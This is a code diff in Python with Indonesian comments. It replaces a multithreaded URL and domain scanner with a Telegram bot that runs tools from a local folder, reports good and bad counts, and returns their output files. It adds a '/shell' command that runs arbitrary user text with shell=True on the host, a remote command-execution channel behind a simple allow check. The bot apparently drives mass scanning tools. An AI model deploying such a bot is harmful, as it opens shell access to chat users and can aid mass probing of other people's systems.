+                            await progress_msg.edit_text(txt, parse_mode="Markdown")
+                            last_text = txt
+                        except Exception:
+                            pass
+                        last_edit = now
+            elif p["type"] == "done":
+                stats["done"] = p["total"]
 
-    args = p.parse_args()
+    rc = await proc.wait()
+    try:
+        percent = int(stats.get("current", 0) * 100 / total_known) if total_known else (100 if rc == 0 else 0)
+        bar = make_progress_bar(percent)
+        extra = f"\n✅ {stats.get('good',0)} | ❌ {stats.get('bad',0)}"
+        await progress_msg.edit_text(
+            f"✅ Selesai `/{meta.get('name','tool')}` (exit {rc})\n"
+            f"`{bar}` {percent}% ({stats.get('current',0)}/{total_known or '?'}){extra}",
+            parse_mode="Markdown"
+        )
+    except Exception:
+        pass
 
-    if args.no_color:
-        for a in [x for x in dir(C) if not x.startswith("_")]:
-            setattr(C, a, "")
+    text = "\n".join(output_lines)
+    if text:
+        await send_long(update, text)
+    await send_output_files(update, meta)
+    return rc, text
 
-    if not TG_ENABLED:
-        log("WARN", "Telegram not configured (set TG_BOT_TOKEN & TG_CHAT_ID)")
-
-    targets = []
-    if args.url:   targets.append(args.url)
-    if args.list:
-        try:
-            with open(args.list) as f:
-                targets += [l.strip() for l in f if l.strip()]
-        except FileNotFoundError:
-            log("ERR", f"File not found: {args.list}"); sys.exit(1)
-    if not sys.stdin.isatty():
-        for line in sys.stdin:
-            u = extract_url(line)
-            if u: targets.append(u)
-    if not targets:
-        p.print_help(); sys.exit(1)
-
-    targets = list(dict.fromkeys(targets))
-    args.target_list = targets
-
-    print(f"{C.PURPLE}  Configuration:{C.RESET}")
-    print(f"   Targets  : {len(targets)}")
-    print(f"   Threads  : {args.threads}")
-    print(f"   Timeout  : {args.timeout}s")
-    print(f"   Output   : {C.GREEN}domains.txt (server:port + domains){C.RESET}")
-    print(f"   Telegram : {C.GREEN + 'ENABLED' if TG_ENABLED else C.RED + 'DISABLED'}{C.RESET}")
-    print()
-
-    signal.signal(signal.SIGINT,
-                  lambda s,f: (print_summary(time.time()-t0, len(targets)), sys.exit(0)))
-    t0 = time.time()
-
-    if len(targets) == 1:
-        scan(targets[0], args)
+async def send_long(update: Update, text: str):
+    if len(text) <= 4000:
+        await update.message.reply_text(text)
     else:
-        with ThreadPoolExecutor(max_workers=args.threads) as ex:
-            futs = [ex.submit(scan, t, args) for t in targets]
-            for _ in as_completed(futs):
-                if args.rate_limit: time.sleep(args.rate_limit)
+        fn = os.path.join(TEMP_DIR, "output.txt")
+        with open(fn, "w", encoding="utf-8") as f:
+            f.write(text)
+        with open(fn, "rb") as f:
+            await update.message.reply_document(f, filename="output.txt")
 
-    print_summary(time.time()-t0, len(targets))
+async def send_output_files(update: Update, meta):
+    for fname in meta.get("outputs", []):
+        path = os.path.join(meta["_dir"], fname)
+        if os.path.isfile(path) and os.path.getsize(path) > 0:
+            with open(path, "rb") as f:
+                await update.message.reply_document(f, filename=fname)
+
+# ══════════════════════════════════════════════════════════════
+#  WIZARD
+# ══════════════════════════════════════════════════════════════
+async def cmd_help(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    tools = discover_tools()
+    lines = ["🤖 *Tool Bot*\n"]
+    if not tools:
+        lines.append("_Tidak ada tool di folder tools/_")
+    else:
+        for name, meta in tools.items():
+            lines.append(f"• /{name} — {meta.get('desc','')}")
+    lines.append("\nKetik /<tool> untuk wizard.")
+    lines.append("/shell <cmd> — shell bebas")
+    await update.message.reply_text("\n".join(lines), parse_mode="Markdown")
+
+async def start_tool(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not is_allowed(update): return ConversationHandler.END
+    tools = discover_tools()
+    key = update.message.text.split()[0][1:].lower()
+    if key not in tools:
+        await update.message.reply_text(f"Tool '{key}' tidak ada. Cek /help")
+        return ConversationHandler.END
+    meta = tools[key]
+    inputs = meta.get("inputs", [])
+    if not inputs:
+        await run_tool_stream(update, meta, {})
+        return ConversationHandler.END
+    ctx.user_data.clear()
+    ctx.user_data.update({"tool": key, "meta": meta, "inputs": inputs, "answers": {}, "idx": 0})
+    await ask_next(update, ctx)
+    return STATE[0]
+
+async def ask_next(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    idx = ctx.user_data["idx"]
+    inputs = ctx.user_data["inputs"]
+    if idx >= len(inputs):
+        meta = ctx.user_data["meta"]; answers = ctx.user_data["answers"]
+        await run_tool_stream(update, meta, answers)
+        ctx.user_data.clear()
+        return ConversationHandler.END
+    inp = inputs[idx]
+    label = inp.get("label", inp["key"]); typ = inp.get("type", "text")
+    default = inp.get("default", ""); req = inp.get("required", True)
+    hint = "Kirim file .txt ATAU ketik teks" if typ == "file_or_text" else (
+        f"Ketik angka (default: {default})" if typ == "number" and default != "" else
+        "Ketik angka" if typ == "number" else "Ketik teks")
+    if not req: hint += " — /skip untuk kosongkan"
+    await update.message.reply_text(f"📥 {label}\n{hint}")
+
+async def handle_input(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not is_allowed(update): return ConversationHandler.END
+    inputs = ctx.user_data.get("inputs")
+    if not inputs: return ConversationHandler.END
+    inp = inputs[ctx.user_data["idx"]]
+    typ = inp.get("type", "text"); key = inp["key"]
+
+    if typ == "number":
+        txt = (update.message.text or "").strip()
+        if txt.startswith("/skip"):
+            ctx.user_data["answers"][key] = inp.get("default")
+        else:
+            try: ctx.user_data["answers"][key] = int(txt)
+            except ValueError:
+                await update.message.reply_text("Harus angka. Coba lagi."); return STATE[0]
+    elif typ == "file_or_text":
+        if update.message.document:
+            doc = update.message.document
+            fn = os.path.join(TEMP_DIR, doc.file_name or "input.txt")
+            file = await doc.get_file()
+            await file.download_to_drive(fn)
+            ctx.user_data["answers"][key] = fn
+            await update.message.reply_text(f"📎 File diterima: {fn}")
+        else:
+            txt = (update.message.text or "").strip()
+            if txt.startswith("/skip"):
+                ctx.user_data["answers"][key] = inp.get("default", "")
+            else:
+                fn = os.path.join(TEMP_DIR, f"input_{key}.txt")
+                with open(fn, "w", encoding="utf-8") as f: f.write(txt)
+                ctx.user_data["answers"][key] = fn
+                await update.message.reply_text(f"📝 Teks disimpan ke {fn}")
+    else:
+        txt = (update.message.text or "").strip()
+        ctx.user_data["answers"][key] = inp.get("default", "") if txt.startswith("/skip") else txt
+
+    ctx.user_data["idx"] += 1
+    await ask_next(update, ctx)
+    return STATE[0]
+
+async def cmd_skip(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    return await handle_input(update, ctx)
+
+async def cmd_cancel(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    ctx.user_data.clear()
+    await update.message.reply_text("❌ Dibatalkan.")
+    return ConversationHandler.END
+
+async def cmd_shell(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not is_allowed(update): return
+    cmd = " ".join(ctx.args)
+    if not cmd: return await update.message.reply_text("Usage: /shell <cmd>")
+    await update.message.chat.send_action("typing")
+    try:
+        r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=TIMEOUT)
+        out = strip_ansi((r.stdout or "") + (r.stderr or ""))
+        await send_long(update, f"$ {cmd}\n\n{out.strip() or '[no output]'}")
+    except Exception as e:
+        await update.message.reply_text(f"[error] {e}")
+
+# ══════════════════════════════════════════════════════════════
+def main():
+    tools = discover_tools()
+    print(f"[*] TOOL_DIR  : {TOOL_DIR}")
+    print(f"[*] Tools     : {', '.join(tools.keys()) if tools else 'none'}")
+    app = Application.builder().token(TG_TOKEN).build()
+    app.add_handler(CommandHandler("help", cmd_help))
+    app.add_handler(CommandHandler("shell", cmd_shell))
+    if tools:
+        conv = ConversationHandler(
+            entry_points=[CommandHandler(list(tools.keys()), start_tool)],
+            states={STATE[0]: [
+                MessageHandler(filters.Document.ALL | filters.TEXT, handle_input),
+                CommandHandler("skip", cmd_skip),
+                CommandHandler("cancel", cmd_cancel),
+            ]},
+            fallbacks=[CommandHandler("cancel", cmd_cancel)],
+        )
+        app.add_handler(conv)
+    else:
+        print("[!] Tidak ada tool, ConversationHandler tidak didaftarkan.")
+    print("[*] Bot running...")
+    app.run_polling()
 
 if __name__ == "__main__":
-    try:
-        main()
-    except KeyboardInterrupt:
-        print(f"\n{C.RED}[!] Interrupted.{C.RESET}"); sys.exit(0)
+    main()
